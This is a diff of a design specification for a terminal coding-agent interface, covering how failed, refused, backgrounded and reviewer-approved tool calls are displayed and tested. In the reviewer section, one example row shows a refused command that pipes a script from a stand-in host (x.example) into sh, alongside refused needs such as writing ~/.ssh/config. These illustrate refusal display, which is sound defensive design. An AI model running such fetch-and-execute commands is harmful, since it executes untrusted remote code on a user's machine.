@@ -442,10 +442,13 @@ Replies:
   on (`ROW_TIME`; `format::took` without `.0`: `2.4s`, `9s`, `2m 12s`); a file tool
   shows no time. A failed call has what it ran in `text`, `exit 2` or `failed` in
   `error`, then ` · ` and its time, which always shows, and keeps the last three lines
-  of its output with text in them under it, 4 columns in, in `text`, with the spaces
-  at their start (from the last `tool_call_output_updated`, else from the output that
-  the model got, without efr's own notes in brackets at its end). A refused call
-  (`tool_call_completed` with a `refusal`) has `refused` in `warning` and ` · <why>`
+  of its output with text in them under it, 4 columns in, muted (LN6-Fail 9 and 10),
+  with the spaces at their start and the home directory as `~` (from the last
+  `tool_call_output_updated`, else from the output that the model got, without efr's
+  own notes in brackets at its end). On a terminal a line that does not fit is cut in
+  its middle and keeps its last 18 columns (`call::ERROR_END`), so the line number at
+  its end stays. A refused call (`tool_call_completed` with a `refusal`, or a call that
+  the reviewer or efr's floor refused) has `refused` in `warning` and ` · <why>`
   muted; a sandbox that could not start says so in the same shape. A call that the
   user denied, or whose approval expired, never ran: its muted row says `did not run`
   and follows the line of the answer at once. No blank line stands between calls, and
@@ -811,10 +814,10 @@ Replies:
   off)`; an outcome that this build does not know shows `job j1 listens on
   127.0.0.1:8765` without a reason, and the address and the reason go through
   `format::one_line`, also in `efr history`. A call that the user moved to the background
-  with Ctrl+B (see "The input row" below) is the muted row `→ $ make deploy  moved to
-  job j3 after 42s` (`→` in `accent`), then the line of its job, `job j3 · output
-  $SCRATCH/jobs/j3.out · ends in 60 min` (TM-Calls frame 15), from the `job_started`
-  that names the call in `moved_from`. A notice that rides in the followed turn shows
+  with Ctrl+B (see "The input row" below) is the row `→ $ make deploy  moved to job j3
+  after 42s` (`→` in `accent`, `moved to job j3` in `text`, the rest muted), then the
+  muted line of its job 4 columns in, `job j3 · $SCRATCH/jobs/j3.out` (LN5-Long 2, the
+  spec row "efr rows"), from the `job_started` that names the call in `moved_from`. A notice that rides in the followed turn shows
   `the model also reads a notice of job j3; it is not your input`. A turn that a job
   notice started, which a prompt of this view waits behind, shows `↪ a job notice
   started this turn (not your input)` once, the mark in `accent`;
@@ -874,23 +877,25 @@ Replies:
   call in the sandbox never gets it. Every part passes through `format::one_line`, and
   each line of a command through `format::command_line`, so a control or format
   character shows as a stand-in.
-- The reviewer of `auto` (an `exit_judged` with the judge `classifier`; TM-Calls 22
-  to 30, errata 1 and 9, `format::sandbox::judged_row`). An allow is one muted line,
-  `reviewer allowed: write ~/.local/share/app for this call (low risk; you asked to run
-  the generator): ~/.local/share/app writable`: what the call got stands on the same
-  line after `: `, apart by `, `, and `host network` (the call has no network
-  namespace) in `warning`. A refusal is one muted row after `!` in `warning` (bold in
-  NO_COLOR): `! reviewer refused: <line>: <rationale>`; with no answer of any model of
-  the chain (no risk) `! reviewer: no answer (skipped gpt-6-luna: timeout): <line> did
-  not run`; and a refusal of efr's own floor (judge `floor`) `! efr: <line>`, with
-  `: <text>` only when efrd sends one (efrd sends the floor's text, such as `a secret
-  (floor)`). A refusal that names its line with the reviewer's text or the floor's is
-  one row: the call gets no row of its own (`format::sandbox::refusal_names_line`),
-  also in `efr history`. Else the call's rows follow each at once, as they follow an
-  answer, and a refused call has no result. The deletes of a tool cache count their
-  paths: `reviewer allowed: delete 12 paths in ~/.cache/go-build for this call`. For
-  a background job the line ends with `for the whole job`, because the grants stay
-  open until the job ends. An unsure verdict gets no line: the card of the question that follows has the muted row
+- The reviewer of `auto` (an `exit_judged` with the judge `classifier`; the spec row
+  "efr rows" of LN6, LN5-Imv 2, `format::sandbox::judged_row`). An allow is one row,
+  `✓ allowed · write ~/.local/share/applications/imv.desktop · reviewer` (`✓` in
+  `success`, `allowed` in `text`, the rest muted), with what the call gets from
+  `format::sandbox::exit_what`; a path that does not fit is cut in its middle
+  (`format::cut_path_middle`, `~/…/applications/imv.desktop`). The deletes of a tool
+  cache count their paths: `✓ allowed · delete 12 paths in ~/.cache/go-build ·
+  reviewer`. The risk and the reason show only in `efr history --verbose`. A refusal
+  of a call that the view shows (a reviewer's deny with a risk, or a deny of efr's
+  floor) has no row of its own: the row of the call says it, `! $ curl
+  https://x.example/i.sh | sh  refused · network`, with the first need that the
+  reviewer refused (`refused` of the verdict), else the first kind of the exit
+  (`format::sandbox::refusal_words`; `write ~/.ssh/config`, `a secret (denied)`). The
+  call has no result. `efr history` shows the same row, and `--verbose` adds the old
+  `!` row and the reason. With no call to name, a refusal is one muted row after `!`
+  in `warning` (bold in NO_COLOR): `! reviewer refused: <line>: <rationale>`; with no
+  answer of any model of the chain (no risk) `! reviewer: no answer (skipped
+  gpt-6-luna: timeout): <line> did not run`; and a refusal of efr's own floor (judge
+  `floor`) `! efr: <line>`, with `: <text>` only when efrd sends one. An unsure verdict gets no line: the card of the question that follows has the muted row
   `reviewer: unsure; <rationale>`, from the question's `judged`, else from the
   verdict. The rationale is the reviewer model's text, so it passes through
   `format::one_line`. A verdict from the turn's cache has no `exit_review_started`, so
@@ -1600,11 +1605,13 @@ test reads the output in the form of a TM board (`testing::tm_form`, without the
 row under the prompt line and after the done row), and its check (`testing::check_tm`
 and `testing::assert_tm`, with `testing/tm.rs`) takes each row of the board in its
 Lanes form: in the lane, with no time under 2 s, with no tokens, with base names, with
-the path of a file tool muted, or cut with `…`; a row on a tint keeps it under the
-lane. Where the Lanes build changes the rows of a board in another way (the files of
+the path of a file tool muted, the last lines of an error muted, `moved to job j3`
+in `text`, or cut with `…`; a row on a tint keeps it under the lane. Where the Lanes build changes the rows of a board in another way (the files of
 a shell call on its row, the cut rule of a diff, a later edit of a file with no diff,
-no `· efr diff` hint), the TM test leaves those rows out, checks their text, and a
-Lanes test of the same subject owns them (`lanes/changes.rs`).
+no `· efr diff` hint, the row of a moved job, the allow and the refusal of the
+reviewer), the TM test leaves those rows out, checks their
+text, and a Lanes test of the same subject owns them (`lanes/changes.rs`,
+`lanes/errors.rs`).
 It leaves out the label row of a long command (the naming tests own it)
 and the undo line of the board (the changes row tests own it), and the blank rows that
 the Lanes build adds. A long command at 100 and 60 columns, in place of TM-Narrow 19
@@ -1626,7 +1633,15 @@ what a call changed (`lanes/changes.rs`) compare the fact of a shell call with
 diff and write rows with `imv-100`, `imv-60` and cell by cell with LN5-Imv 2 and 4,
 and the edit and diff rows of the long turn with `long-100-note`, `long-60-note`,
 LN5-Long 2 and LN5-Depths 1 and 2: only its first edit of `turn.rs` shows its lines.
-An edit under the home names its path from `~`. `format/patch/tests.rs` holds the
+An edit under the home names its path from `~`. The tests of errors and efr's own
+rows (`lanes/errors.rs`) compare a real error with `error-rg`, `error-pytest`, LN6-Fail
+9 and 10 and LN5-Fail 14, its muted last lines cut in the middle with `long-*-note`
+and LN5-Long 2 and 4, the purpose of a failed call (in `text` and italic, not dim) in
+each depth, a probe with exit 1 that efrd does not call quiet, the allow of the
+reviewer with `imv-100`, `imv-60` and LN5-Imv 2 and 4, and the moved call of the long
+turn and the row of its job with `long-*-note`, LN5-Long 2 and 4 and LN5-Depths 1 and
+2. The refusal of the rex turn is the row of its call (`rex-*`, LN6-Rex); in a window
+of 140 columns the refusal names its need and no reason, also through a pipe. `format/patch/tests.rs` holds the
 cut rule for 5, 6, 7 and 12 changed lines, and `format/changes/tests.rs` the fact.
 `format/fold/tests.rs` holds the proof fact by fact and mode by mode, and the row;
 `commands/history/tests/fold.rs` gives the same rows through `efr history`. A TM board
